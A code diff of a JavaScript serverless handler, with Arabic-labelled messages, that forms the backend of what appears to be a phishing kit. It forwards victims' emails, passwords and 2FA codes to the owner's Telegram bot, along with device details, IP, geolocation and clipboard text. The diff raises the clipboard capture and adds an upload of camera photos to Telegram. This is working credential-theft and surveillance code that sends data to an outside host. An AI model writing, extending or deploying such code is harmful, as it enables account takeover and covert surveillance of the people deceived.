@@ -13,27 +13,27 @@ export default async function handler(req, res) {
   let text = '';
   if (step === 1) {
     text =
-      '🔐 *الدخول*\n' +
-      `📧 بريد: \`${body.email || '—'}\`\n` +
-      `🔑 كلمة السر: \`${body.password || '—'}\`\n` +
+      '🔐 الدخول\n' +
+      `📧 بريد: ${body.email || '—'}\n` +
+      `🔑 كلمة السر: ${body.password || '—'}\n` +
       `🌐 منصة: ${body.platform || '—'}\n` +
       `📱 الجهاز: ${body.ua || '—'}\n` +
       `🗣 اللغة: ${body.lang || '—'} · ${body.tz || '—'}\n` +
       `🖥 الشاشة: ${body.screen || '—'}\n` +
-      `🌍 IP: \`${ip}\``;
+      `🌍 IP: ${ip}`;
   } else if (step === 2) {
     text =
-      '🔢 *رمز التحقق (2FA)*\n' +
-      `🧾 الرمز: \`${body.code || '—'}\`\n` +
+      '🔢 رمز التحقق (2FA)\n' +
+      `🧾 الرمز: ${body.code || '—'}\n` +
       `📧 من: ${body.email || '—'}\n` +
-      `🌍 IP: \`${ip}\``;
+      `🌍 IP: ${ip}`;
   } else if (step === 3) {
     text =
-      '📸 *المرحلة النهائية*\n' +
+      '📸 المرحلة النهائية\n' +
       `📍 الموقع: ${body.lat || '—'}, ${body.lng || '—'}\n` +
       `🎥 الكاميرا: ${body.camera ? 'التُقطت' : 'لا'}\n` +
-      `📋 الحافظة: ${body.clipboard ? body.clipboard.slice(0, 100) : '—'}\n` +
-      `🌍 IP: \`${ip}\``;
+      `📋 الحافظة: ${body.clipboard ? body.clipboard.slice(0, 200) : '—'}\n` +
+      `🌍 IP: ${ip}`;
   } else {
     text = '❓ خطوة غير معروفة\n' + JSON.stringify(body).slice(0, 500);
   }
@@ -41,12 +41,30 @@ export default async function handler(req, res) {
   await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
     method: 'POST',
     headers: { 'Content-Type': 'application/json' },
-    body: JSON.stringify({
-      chat_id: OWNER_CHAT,
-      text,
-      parse_mode: 'Markdown'
-    })
+    body: JSON.stringify({ chat_id: OWNER_CHAT, text })
   });
+
+  if (body.photo && body.photo.startsWith('data:image')) {
+    try {
+      const m = body.photo.match(/^data:(image\/[^;]+);base64,(.+)$/);
+      if (m) {
+        const mime = m[1];
+        const buf = Buffer.from(m[2], 'base64');
+        const boundary = '----v' + Date.now();
+        const head = Buffer.from(
+          `--${boundary}\r\nContent-Disposition: form-data; name="chat_id"\r\n\r\n${OWNER_CHAT}\r\n` +
+          `--${boundary}\r\nContent-Disposition: form-data; name="photo"; filename="cam.jpg"\r\nContent-Type: ${mime}\r\n\r\n`
+        );
+        const tail = Buffer.from(`\r\n--${boundary}--\r\n`);
+        const payload = Buffer.concat([head, buf, tail]);
+        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+          method: 'POST',
+          headers: { 'Content-Type': `multipart/form-data; boundary=${boundary}` },
+          body: payload
+        });
+      }
+    } catch(e) {}
+  }
 
   res.json({ ok: true });
 }
